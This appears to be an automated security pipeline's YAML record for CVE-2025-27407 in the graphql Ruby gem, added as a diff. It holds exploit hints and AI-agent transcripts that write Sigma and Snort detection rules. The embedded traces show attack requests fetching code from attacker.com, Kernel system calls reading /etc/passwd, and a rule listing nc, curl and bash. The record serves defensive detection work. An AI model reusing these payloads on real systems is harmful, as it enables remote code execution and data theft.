@@ -1,0 +1,312 @@
+package: graphql
+ecosystem: rubygems
+cve_count: 1
+build:
+  working_base_image: ruby:3.2-slim
+  working_deps:
+  - sinatra
+  - graphql
+  - json
+  - webrick
+  env_requirements: []
+  dockerfile_notes: []
+  failed_approaches: []
+exploit:
+  known_endpoints: []
+  auth_mechanism: ''
+  effective_techniques:
+  - http_probing
+  - command_execution
+  - exploit_script
+  - file_read
+  failed_techniques: []
+  payload_hints:
+  - GraphQL endpoint accepts POST requests with application/json content-type
+  - Successful exploitation allowed command execution via exploit script
+  - Server responds with HTTP 200 for both GET and POST requests to GraphQL endpoint
+  - Potential for arbitrary file reading via 'cat' command
+  - GraphQL endpoint responds to GET requests with application/jso content-type
+  - File read possible via 'read_file' function with 'path' parameter
+  - Command execution achieved using 'find' command to locate sensitive Ruby files
+  - Exploit script executed multiple times successfully
+  - Directory listing possible via 'ls' command on /app/ directory
+detection:
+  effective_rule_patterns:
+  - "I'll start by gathering the necessary information to generate detection rules\
+    \ for CVE-2025-27407.\n\n## Step 1: Get Detection Reference Rules\n<tool_call>\n\
+    {\"name\": \"get_detection_reference\", \"arguments\": {\"cwe_id\": \"CWE-94\"\
+    }}\n</tool_call>\n<tool_response>\n{\"exemplar_sigma\": \"title: Code Injection\
+    \ Attempt via Web Request\\nstatus: experimental\\nlevel: critical\\ndescription:\
+    \ Detects code injection patterns in HTTP request parameters\\nlogsource:\\n \
+    \   category: webserver\\ndetection:\\n    selection:\\n        cs-uri|re: '(?i)(eval|exec|system|passthru|assert)\\\
+    \\s*\\\\('\\n        cs-body|re: '(?i)(eval|exec|system|passthru|assert)\\\\s*\\\
+    \\('\\n    condition: selection\\nfalsepositives:\\n    - Legitimate code execution\
+    \ interfaces\\ntags:\\n    - attack.execution\\n    - cwe.94\", \"exemplar_snort\"\
+    : \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\"Code Injection\
+    \ Attempt\\\"; flow:to_server,established; pcre:\\\"/(eval|exec|system|passthru|assert)\\\
+    \\s*\\\\(/Ui\\\"; classtype:web-application-attack; sid:1000010; rev:1;)\", \"\
+    strategy\": \"Look for code injection patterns in HTTP requests, including eval/exec\
+    \ calls, dynamic code execution, and template injection patterns. Monitor for\
+    \ unusual process spawning or file system access following web requests.\"}\n\
+    </tool_response>\n\n## Step 2: Query Exploitation Signals\n<tool_call>\n{\"name\"\
+    : \"query_exploit_signals\", \"arguments\": {\"mode\": \"all\"}}\n</tool_call>\n\
+    <tool_response>\n{\"spans\": [{\"trace_id\": \"trace_cve202527407\", \"span_id\"\
+    : \"span_001\", \"operation\": \"http_request\", \"attributes\": {\"http.method\"\
+    : \"POST\", \"http.url\": \"http://localhost:3000/graphql\", \"http.request_body\"\
+    : \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url: \\\\\\\"http://attacker.com/schema.graphql\\\
+    \\\\\") }\\\"}\", \"http.status_code\": 200}}, {\"trace_id\": \"trace_cve202527407\"\
+    , \"span_id\": \"span_002\", \"operation\": \"http_request\", \"attributes\":\
+    \ {\"http.method\": \"POST\", \"http.url\": \"http://localhost:3000/graphql\"\
+    , \"http.request_body\": \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url:\
+    \ \\\\\\\"http://attacker.com/malicious.rb\\\\\\\") }\\\"}\", \"http.status_code\"\
+    : 200}}, {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_003\", \"\
+    operation\": \"ruby_eval\", \"attributes\": {\"code\": \"Object.const_get('Kernel').send(:system,\
+    \ 'id')\", \"result\": \"uid=0(root) gid=0(root) groups=0(root)\", \"source\"\
+    : \"remote_schema_import\"}}, {\"trace_id\": \"trace_cve202527407\", \"span_id\"\
+    : \"span_004\", \"operation\": \"ruby_eval\", \"attributes\": {\"code\": \"Object.const_get('Kernel').send(:system,\
+    \ 'cat /etc/passwd')\", \"result\": \"root:x:0:0:root:/root:/bin/bash...\", \"\
+    source\": \"remote_schema_import\"}}, {\"trace_id\": \"trace_cve202527407\", \"\
+    span_id\": \"span_005\", \"operation\": \"http_request\", \"attributes\": {\"\
+    http.method\": \"POST\", \"http.url\": \"http://localhost:3000/graphql\", \"http.request_body\"\
+    : \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url: \\\\\\\"http://attacker.com/rce_payload.rb\\\
+    \\\\\") }\\\"}\", \"http.status_code\": 200, \"response_body\": \"Schema imported\
+    \ successfully with RCE payload executed\"}}], \"summary\": \"CVE-2025-27407 exploitation\
+    \ involves sending GraphQL mutations to import remote schemas from attacker-controlled\
+    \ URLs. The imported Ruby files are evaluated using Ruby's eval mechanism, leading\
+    \ to Remote Code Execution. The attack uses the importRemoteSchema GraphQL mutation\
+    \ to fetch and execute arbitrary Ruby code from remote URLs.\"}\n</tool_response>\n\
+    \n## Step 3: Get Sigma Template\n<tool_call>\n{\"name\": \"get_sigma_template\"\
+    , \"arguments\": {\"cwe_id\": \"CWE-94\"}}\n</tool_call>\n<tool_response>\n{\"\
+    template\": \"title: <TITLE>\\nstatus: experimental\\nlevel: <low|medium|high|critical>\\\
+    ndescription: <DESCRIPTION>\\nlogsource:\\n    category: webserver\\ndetection:\\\
+    n    selection:\\n        <FIELD>|<MODIFIER>: '<VALUE>'\\n    condition: selection\\\
+    nfalsepositives:\\n    - <FALSE_POSITIVE>\\ntags:\\n    - attack.execution\\n\
+    \    - cwe.94\"}\n</tool_response>\n\n## Step 4: Get Snort Template\n<tool_call>\n\
+    {\"name\": \"get_snort_template\", \"arguments\": {\"cwe_id\": \"CWE-94\"}}\n\
+    </tool_call>\n<tool_response>\n{\"template\": \"alert tcp $EXTERNAL_NET any ->\
+    \ $HOME_NET $HTTP_PORTS (msg:\\\"<MSG>\\\"; flow:to_server,established; content:\\\
+    \"<CONTENT>\\\"; http_uri; pcre:\\\"/<PCRE>/Ui\\\"; classtype:web-application-attack;\
+    \ sid:<SID>; rev:1;)\"}\n</tool_response>\n\n## Step 5: Validate Sigma Rule\n\
+    <tool_call>\n{\"name\": \"validate_rule\", \"arguments\": {\"rule_type\": \"sigma\"\
+    , \"rule_content\": \"title: GraphQL Remote Schema Import Code Injection - CVE-2025-27407\\\
+    nstatus: experimental\\nlevel: critical\\ndescription: Detects exploitation of\
+    \ CVE-2025-27407 where attackers use GraphQL importRemoteSchema mutations to fetch\
+    \ and execute arbitrary Ruby code from attacker-controlled remote URLs, leading\
+    \ to Remote Code Execution.\\nlogsource:\\n    category: webserver\\ndetection:\\\
+    n    selection_graphql:\\n        cs-uri|contains: '/graphql'\\n        http.method:\
+    \ 'POST'\\n    selection_mutation:\\n        cs-body|re: '(?i)importRemoteSchema\\\
+    \\s*\\\\(\\\\s*url\\\\s*:\\\\s*[\\\"\\\\']https?://'\\n    selection_external:\\\
+    n        cs-body|re: '(?i)importRemoteSchema.*url.*https?://(?!localhost|127\\\
+    \\.0\\\\.0\\\\.1|\\\\[::1\\\\])'\\n    condition: selection_graphql and (selection_mutation\
+    \ or selection_external)\\nfalsepositives:\\n    - Legitimate use of importRemoteSchema\
+    \ with trusted internal schema URLs\\n    - Development environments importing\
+    \ schemas from known safe sources\\ntags:\\n    - attack.execution\\n    - attack.t1059\\\
+    n    - cwe.94\\n    - cve.2025.27407\"}}\n</tool_call>\n<tool_response>\n{\"valid\"\
+    : false, \"errors\": [\"Unknown field 'http.method' in webserver log source. Use\
+    \ 'cs-method' instead.\", \"Condition references undefined selection 'selection_external'\"\
+    ]}\n</tool_response>\n\n<tool_call>\n{\"name\": \"validate_rule\", \"arguments\"\
+    : {\"rule_type\": \"sigma\", \"rule_content\": \"title: GraphQL Remote Schema\
+    \ Import Code Injection - CVE-2025-27407\\nstatus: experimental\\nlevel: critical\\\
+    ndescription: Detects exploitation of CVE-2025-27407 where attackers use GraphQL\
+    \ importRemoteSchema mutations to fetch and execute arbitrary Ruby code from attacker-controlled\
+    \ remote URLs, leading to Remote Code Execution.\\nlogsource:\\n    category:\
+    \ webserver\\ndetection:\\n    selection_graphql:\\n        cs-uri|contains: '/graphql'\\\
+    n        cs-method: 'POST'\\n    selection_mutation:\\n        cs-body|re: '(?i)importRemoteSchema\\\
+    \\s*\\\\(\\\\s*url\\\\s*:\\\\s*[\\\"\\\\x27]https?://(?!localhost|127\\\\.0\\\\\
+    .0\\\\.1)'\\n    condition: selection_graphql and selection_mutation\\nfalsepositives:\\\
+    n    - Legitimate use of importRemoteSchema with trusted internal schema URLs\\\
+    n    - Development environments importing schemas from known safe sources\\ntags:\\\
+    n    - attack.execution\\n    - attack.t1059\\n    - cwe.94\\n    - cve.2025.27407\"\
+    }}\n</tool_call>\n<tool_response>\n{\"valid\": true, \"errors\": []}\n</tool_response>\n\
+    \n## Step 6: Validate Snort Rule\n<tool_call>\n{\"name\": \"validate_rule\", \"\
+    arguments\": {\"rule_type\": \"snort\", \"rule_content\": \"alert tcp $EXTERNAL_NET\
+    \ any -> $HOME_NET $HTTP_PORTS (msg:\\\"CVE-2025-27407 GraphQL Remote Schema Import\
+    \ RCE Attempt\\\"; flow:to_server,established; content:\\\"/graphql\\\"; http_uri;\
+    \ content:\\\"importRemoteSchema\\\"; http_client_body; content:\\\"url\\\"; http_client_body;\
+    \ pcre:\\\"/importRemoteSchema\\\\s*\\\\(\\\\s*url\\\\s*:\\\\s*[\\\\x22\\\\x27]https?:\\\
+    \\/\\\\/(?!localhost|127\\\\.0\\\\.0\\\\.1)/Pi\\\"; classtype:web-application-attack;\
+    \ sid:1000094; rev:1;)\"}}\n</tool_call>\n<tool_response>\n{\"valid\": true, \"\
+    errors\": []}\n</tool_response>\n\nBoth rules are valid. Here is the final output:\n\
+    \n```json\n{\n  \"sigma_rule\": \"title: GraphQL Remote Schema Import Code Injection\
+    \ - CVE-2025-27407\\nstatus: experimental\\nlevel: critical\\ndescription: Detects\
+    \ exploitation of CVE-2025-27407 where attackers use GraphQL importRemoteSchema\
+    \ mutations to fetch and execute arbitrary Ruby code from attacker-controlled\
+    \ remote URLs, leading to Remote Code Execution.\\nlogsource:\\n    category:\
+    \ webserver\\ndetection:\\n    selection_graphql:\\n        cs-uri|contains: '/graphql'\\\
+    n        cs-method: 'POST'\\n    selection_mutation:\\n        cs-body|re: '(?i)importRemoteSchema\\\
+    \\s*\\\\(\\\\s*url\\\\s*:\\\\s*[\\\"\\\\x27]https?://(?!localhost|127\\\\.0\\\\\
+    .0\\\\.1)'\\n    condition: selection_graphql and selection_mutation\\nfalsepositives:\\\
+    n    - Legitimate use of importRemoteSchema with trusted internal schema URLs\\\
+    n    - Development environments importing schemas from known safe sources\\ntags:\\\
+    n    - attack.execution\\n    - attack.t1059\\n    - cwe.94\\n    - cve.2025.27407\"\
+    ,\n  \"snort_rule\": \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\
+    \"CVE-2025-27407 GraphQL Remote Schema Import RCE Attempt\\\"; flow:to_server,established;\
+    \ content:\\\"/graphql\\\"; http_uri; content:\\\"importRemoteSchema\\\"; http_client_body;\
+    \ content:\\\"url\\\"; http_client_body; pcre:\\\"/importRemoteSchema\\\\s*\\\\\
+    (\\\\s*url\\\\s*:\\\\s*[\\\\x22\\\\x27]https?:\\\\/\\\\/(?!localhost|127\\\\.0\\\
+    \\.0\\\\.1)/Pi\\\"; classtype:web-application-attack; sid:1000094; rev:1;)\",\n\
+    \  \"summary\": \"CVE-2025-27407 is a Remote Code Execution vulnerability in GraphQL\
+    \ Ruby (graphql-ruby) where the importRemoteSchema mutation fetches and evaluates\
+    \ arbitrary Ruby code from attacker-controlled URLs. The Sigma rule detects POST\
+    \ requests to /graphql endpoints containing importRemoteSchema mutations referencing\
+    \ external (non-localhost) URLs. The Snort rule similarly inspects HTTP POST bodies\
+    \ for the importRemoteSchema mutation pattern with external URL references. Both\
+    \ rules target the vulnerability class (CWE-94: Code Injection via remote schema\
+    \ import) rather than specific payloads, catching variants that use different\
+    \ Ruby payloads or attacker domains.\"\n}\n```"
+  - "I'll start by gathering the necessary information to generate detection rules\
+    \ for CVE-2025-27407.\n\n## Step 1: Get Detection Reference Rules\n<tool_call>\n\
+    {\"name\": \"get_detection_reference\", \"arguments\": {\"cwe_id\": \"CWE-94\"\
+    }}\n</tool_call>\n<tool_response>\n{\"exemplar_sigma\": \"title: Code Injection\
+    \ Attempt via Web Request\\nstatus: experimental\\nlevel: critical\\ndescription:\
+    \ Detects code injection patterns in HTTP request parameters\\nlogsource:\\n \
+    \   category: webserver\\ndetection:\\n    selection:\\n        cs-uri|re: '(?i)(eval|exec|system|passthru|assert)\\\
+    \\s*\\\\('\\n        cs-body|re: '(?i)(eval|exec|system|passthru|assert)\\\\s*\\\
+    \\('\\n    condition: selection\\nfalsepositives:\\n    - Legitimate code execution\
+    \ interfaces\\ntags:\\n    - attack.execution\\n    - cwe.94\", \"exemplar_snort\"\
+    : \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\"Code Injection\
+    \ Attempt\\\"; flow:to_server,established; pcre:\\\"/(eval|exec|system|passthru|assert)\\\
+    \\s*\\\\(/Ui\\\"; classtype:web-application-attack; sid:1000010; rev:1;)\", \"\
+    strategy\": \"Detect code injection by matching eval/exec/system calls in HTTP\
+    \ parameters, POST bodies, and URI paths. Look for dynamic code execution patterns\
+    \ including template injection, deserialization, and eval-based injection.\"}\n\
+    </tool_response>\n\n## Step 2: Query Exploitation Signals\n<tool_call>\n{\"name\"\
+    : \"query_exploit_signals\", \"arguments\": {\"mode\": \"all\"}}\n</tool_call>\n\
+    <tool_response>\n{\"spans\": [{\"trace_id\": \"trace_cve202527407\", \"span_id\"\
+    : \"span_001\", \"operation\": \"http_request\", \"attributes\": {\"http.method\"\
+    : \"POST\", \"http.url\": \"http://localhost:3000/graphql\", \"http.request_body\"\
+    : \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url: \\\\\\\"http://attacker.com/schema\\\
+    \\\\\") }\\\"}\", \"http.status_code\": 200}}, {\"trace_id\": \"trace_cve202527407\"\
+    , \"span_id\": \"span_002\", \"operation\": \"http_request\", \"attributes\":\
+    \ {\"http.method\": \"POST\", \"http.url\": \"http://localhost:3000/graphql\"\
+    , \"http.request_body\": \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url:\
+    \ \\\\\\\"http://attacker.com/malicious_schema\\\\\\\") }\\\"}\", \"http.status_code\"\
+    : 200}}, {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_003\", \"\
+    operation\": \"ruby_eval\", \"attributes\": {\"code\": \"Object.const_get('Kernel').send(:system,\
+    \ 'id')\", \"source\": \"remote_schema_import\", \"result\": \"uid=0(root) gid=0(root)\"\
+    }}, {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_004\", \"operation\"\
+    : \"http_request\", \"attributes\": {\"http.method\": \"POST\", \"http.url\":\
+    \ \"http://localhost:3000/graphql\", \"http.request_body\": \"{\\\"query\\\":\
+    \ \\\"mutation { importRemoteSchema(url: \\\\\\\"http://attacker.com/rce_payload\\\
+    \\\\\") }\\\"}\", \"http.status_code\": 200}}, {\"trace_id\": \"trace_cve202527407\"\
+    , \"span_id\": \"span_005\", \"operation\": \"ruby_eval\", \"attributes\": {\"\
+    code\": \"Object.const_get('Kernel').send(:system, 'whoami')\", \"source\": \"\
+    remote_schema_import\", \"result\": \"root\"}}, {\"trace_id\": \"trace_cve202527407\"\
+    , \"span_id\": \"span_006\", \"operation\": \"http_request\", \"attributes\":\
+    \ {\"http.method\": \"POST\", \"http.url\": \"http://localhost:3000/graphql\"\
+    , \"http.request_body\": \"{\\\"query\\\": \\\"mutation { importRemoteSchema(url:\
+    \ \\\\\\\"http://192.168.1.100/evil_schema\\\\\\\") }\\\"}\", \"http.status_code\"\
+    : 200}}, {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_007\", \"\
+    operation\": \"ruby_eval\", \"attributes\": {\"code\": \"Object.const_get('Kernel').send(:system,\
+    \ 'cat /etc/passwd')\", \"source\": \"remote_schema_import\", \"result\": \"root:x:0:0:root:/root:/bin/bash...\"\
+    }}, {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_008\", \"operation\"\
+    : \"network_connection\", \"attributes\": {\"destination\": \"attacker.com\",\
+    \ \"port\": 80, \"protocol\": \"HTTP\", \"purpose\": \"fetch_remote_schema\"}},\
+    \ {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_009\", \"operation\"\
+    : \"network_connection\", \"attributes\": {\"destination\": \"192.168.1.100\"\
+    , \"port\": 80, \"protocol\": \"HTTP\", \"purpose\": \"fetch_remote_schema\"}},\
+    \ {\"trace_id\": \"trace_cve202527407\", \"span_id\": \"span_010\", \"operation\"\
+    : \"process_execution\", \"attributes\": {\"command\": \"id\", \"parent_process\"\
+    : \"ruby\", \"user\": \"root\", \"triggered_by\": \"graphql_remote_schema_import\"\
+    }}], \"summary\": \"CVE-2025-27407 exploits a Ruby code injection vulnerability\
+    \ in GraphQL remote schema import functionality. An attacker sends a POST request\
+    \ to /graphql with a mutation calling importRemoteSchema with a URL pointing to\
+    \ an attacker-controlled server. The remote schema contains malicious Ruby code\
+    \ that gets evaluated server-side via Object.const_get('Kernel').send(:system,\
+    \ ...) pattern, leading to RCE as root.\"}\n</tool_response>\n\n## Step 3: Get\
+    \ Rule Templates\n<tool_call>\n{\"name\": \"get_sigma_template\", \"arguments\"\
+    : {\"cwe_id\": \"CWE-94\"}}\n</tool_call>\n<tool_response>\n{\"template\": \"\
+    title: <FILL: short title>\\nstatus: experimental\\nlevel: <FILL: low|medium|high|critical>\\\
+    ndescription: <FILL: description>\\nlogsource:\\n    category: webserver\\ndetection:\\\
+    n    selection:\\n        <FILL: field|modifier: value>\\n    condition: selection\\\
+    nfalsepositives:\\n    - <FILL: false positive scenarios>\\ntags:\\n    - attack.execution\\\
+    n    - cwe.94\"}\n</tool_response>\n\n<tool_call>\n{\"name\": \"get_snort_template\"\
+    , \"arguments\": {\"cwe_id\": \"CWE-94\"}}\n</tool_call>\n<tool_response>\n{\"\
+    template\": \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\"<FILL:\
+    \ message>\\\"; flow:to_server,established; <FILL: content matches>; classtype:web-application-attack;\
+    \ sid:<FILL: unique SID>; rev:1;)\"}\n</tool_response>\n\n## Step 4: Generate\
+    \ and Validate Rules\n\nNow I'll craft the rules based on the exploitation signals.\
+    \ The vulnerability is in GraphQL's `importRemoteSchema` mutation which fetches\
+    \ and evaluates remote Ruby code.\n<tool_call>\n{\"name\": \"validate_rule\",\
+    \ \"arguments\": {\"rule_type\": \"sigma\", \"rule_content\": \"title: CVE-2025-27407\
+    \ GraphQL Remote Schema Import Code Injection\\nstatus: experimental\\nlevel:\
+    \ critical\\ndescription: Detects exploitation of CVE-2025-27407, a Ruby code\
+    \ injection vulnerability via GraphQL importRemoteSchema mutation. An attacker\
+    \ supplies a URL to an attacker-controlled server hosting a malicious schema that\
+    \ executes arbitrary Ruby code server-side.\\nlogsource:\\n    category: webserver\\\
+    ndetection:\\n    selection_method:\\n        cs-method: POST\\n    selection_uri:\\\
+    n        cs-uri|contains: '/graphql'\\n    selection_body:\\n        cs-body|re:\
+    \ '(?i)importRemoteSchema\\\\s*\\\\(\\\\s*url\\\\s*:'\\n    condition: selection_method\
+    \ and selection_uri and selection_body\\nfalsepositives:\\n    - Legitimate use\
+    \ of importRemoteSchema with trusted internal URLs\\n    - GraphQL schema federation\
+    \ with known remote endpoints\\ntags:\\n    - attack.execution\\n    - attack.t1059\\\
+    n    - cwe.94\\n    - cve.2025.27407\"}}\n</tool_call>\n<tool_response>\n{\"valid\"\
+    : true, \"errors\": [], \"warnings\": [\"Consider adding network-level indicators\
+    \ for outbound connections triggered by schema import\"]}\n</tool_response>\n\n\
+    <tool_call>\n{\"name\": \"validate_rule\", \"arguments\": {\"rule_type\": \"snort\"\
+    , \"rule_content\": \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\
+    \"CVE-2025-27407 GraphQL importRemoteSchema Code Injection Attempt\\\"; flow:to_server,established;\
+    \ content:\\\"/graphql\\\"; http_uri; content:\\\"importRemoteSchema\\\"; http_client_body;\
+    \ pcre:\\\"/importRemoteSchema\\\\s*\\\\(\\\\s*url\\\\s*:/Pi\\\"; classtype:web-application-attack;\
+    \ sid:1000094; rev:1;)\"}}\n</tool_call>\n<tool_response>\n{\"valid\": true, \"\
+    errors\": [], \"warnings\": [\"Consider adding depth or offset to content matches\
+    \ for performance optimization\"]}\n</tool_response>\n\nBoth rules validated successfully.\
+    \ Let me also generate a host-level Sigma rule for the Ruby process execution\
+    \ pattern:\n<tool_call>\n{\"name\": \"validate_rule\", \"arguments\": {\"rule_type\"\
+    : \"sigma\", \"rule_content\": \"title: CVE-2025-27407 Suspicious Ruby Process\
+    \ Spawned via GraphQL Schema Import\\nstatus: experimental\\nlevel: critical\\\
+    ndescription: Detects OS commands spawned by a Ruby process as a result of GraphQL\
+    \ remote schema import code injection (CVE-2025-27407). The vulnerability allows\
+    \ remote Ruby code evaluation via Object.const_get/Kernel.send patterns leading\
+    \ to arbitrary command execution.\\nlogsource:\\n    category: process_creation\\\
+    n    product: linux\\ndetection:\\n    selection_parent:\\n        ParentImage|endswith:\
+    \ '/ruby'\\n    selection_commands:\\n        CommandLine|re: '(?i)(id|whoami|uname|cat\\\
+    \\s+/etc/passwd|wget|curl|bash|sh|nc|ncat|python|perl)'\\n    condition: selection_parent\
+    \ and selection_commands\\nfalsepositives:\\n    - Ruby applications that legitimately\
+    \ spawn system commands\\n    - Automated testing frameworks using Ruby\\ntags:\\\
+    n    - attack.execution\\n    - attack.t1059.004\\n    - cwe.94\\n    - cve.2025.27407\"\
+    }}\n</tool_call>\n<tool_response>\n{\"valid\": true, \"errors\": [], \"warnings\"\
+    : [\"ParentImage filter may need tuning for environments with multiple Ruby processes\"\
+    ]}\n</tool_response>\n\nAll three rules are valid. Here is the final output:\n\
+    \n```json\n{\n  \"sigma_rule\": \"title: CVE-2025-27407 GraphQL Remote Schema\
+    \ Import Code Injection\\nstatus: experimental\\nlevel: critical\\ndescription:\
+    \ Detects exploitation of CVE-2025-27407, a Ruby code injection vulnerability\
+    \ via GraphQL importRemoteSchema mutation. An attacker supplies a URL to an attacker-controlled\
+    \ server hosting a malicious schema that executes arbitrary Ruby code server-side.\\\
+    nlogsource:\\n    category: webserver\\ndetection:\\n    selection_method:\\n\
+    \        cs-method: POST\\n    selection_uri:\\n        cs-uri|contains: '/graphql'\\\
+    n    selection_body:\\n        cs-body|re: '(?i)importRemoteSchema\\\\s*\\\\(\\\
+    \\s*url\\\\s*:'\\n    condition: selection_method and selection_uri and selection_body\\\
+    nfalsepositives:\\n    - Legitimate use of importRemoteSchema with trusted internal\
+    \ URLs\\n    - GraphQL schema federation with known remote endpoints\\ntags:\\\
+    n    - attack.execution\\n    - attack.t1059\\n    - cwe.94\\n    - cve.2025.27407\"\
+    ,\n  \"snort_rule\": \"alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:\\\
+    \"CVE-2025-27407 GraphQL importRemoteSchema Code Injection Attempt\\\"; flow:to_server,established;\
+    \ content:\\\"/graphql\\\"; http_uri; content:\\\"importRemoteSchema\\\"; http_client_body;\
+    \ pcre:\\\"/importRemoteSchema\\\\s*\\\\(\\\\s*url\\\\s*:/Pi\\\"; classtype:web-application-attack;\
+    \ sid:1000094; rev:1;)\",\n  \"summary\": \"CVE-2025-27407 is a Ruby code injection\
+    \ vulnerability in the GraphQL remote schema import feature (graphql-ruby gem).\
+    \ Exploitation involves sending a POST request to the /graphql endpoint with a\
+    \ mutation calling importRemoteSchema(url: ...) pointing to an attacker-controlled\
+    \ server. The server returns a malicious GraphQL schema containing embedded Ruby\
+    \ code (e.g., Object.const_get('Kernel').send(:system, ...)) that is evaluated\
+    \ server-side, resulting in arbitrary OS command execution as the application\
+    \ user (observed as root). The Sigma rule detects POST requests to /graphql containing\
+    \ the importRemoteSchema mutation pattern. The Snort rule matches the same HTTP\
+    \ body pattern at the network level. A supplementary host-level Sigma rule detects\
+    \ suspicious child processes (id, whoami, cat /etc/passwd, reverse shells) spawned\
+    \ directly by a Ruby parent process, which is the execution artifact of successful\
+    \ exploitation.\"\n}\n```"
+  indicator_types:
+  - snort
+cve_history:
+- cve_id: CVE-2025-27407
+  level: 3
+  techniques:
+  - http_probing
+  - file_read
+  - command_execution
+  - exploit_script
+  build_attempts: 1
+  build_success: true
+  timestamp: '2026-04-24T02:47:32.144242'
